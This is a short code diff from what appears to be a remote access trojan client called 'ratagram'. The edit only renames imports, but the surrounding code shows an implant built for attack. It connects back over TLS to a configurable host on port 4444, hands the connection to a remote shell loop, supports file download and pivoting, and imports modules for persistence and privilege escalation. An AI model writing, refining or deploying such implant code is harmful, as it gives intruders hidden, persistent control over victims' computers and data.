@@ -17,10 +17,10 @@ import threading
 import time
 import uuid
 
-import ratagram_persist as persist
-import ratagram_privesc as privesc
-import ratagram_tls
-from ratagram_common import (
+import persist as persist
+import privesc as privesc
+import tls
+from common import (
     ProtocolError,
     recv_file,
     recv_msg,
@@ -29,7 +29,7 @@ from ratagram_common import (
     send_msg,
     stream_file,
 )
-from ratagram_pivot import PivotClient
+from pivot import PivotClient
 
 HOST = os.environ.get("RATAGRAM_HOST", "127.0.0.1")
 PORT = int(os.environ.get("RATAGRAM_PORT", "4444"))
@@ -78,7 +78,7 @@ def connect():
     Used by the main loop and by every pivot stream, so both honour the same
     certificate pinning.
     """
-    return ratagram_tls.connect(HOST, PORT, CONNECT_TIMEOUT)
+    return tls.connect(HOST, PORT, CONNECT_TIMEOUT)
 
 
 def handle_download(sock, path):
@@ -311,7 +311,7 @@ def main():
                 sock = connect()
                 attempt = 0  # only reset after a real connection, not a bare TCP accept
                 outcome = shell(sock)
-            except (OSError, ProtocolError, ratagram_tls.TLSError):
+            except (OSError, ProtocolError, tls.TLSError):
                 outcome = EXIT_LOST
             finally:
                 if sock is not None:
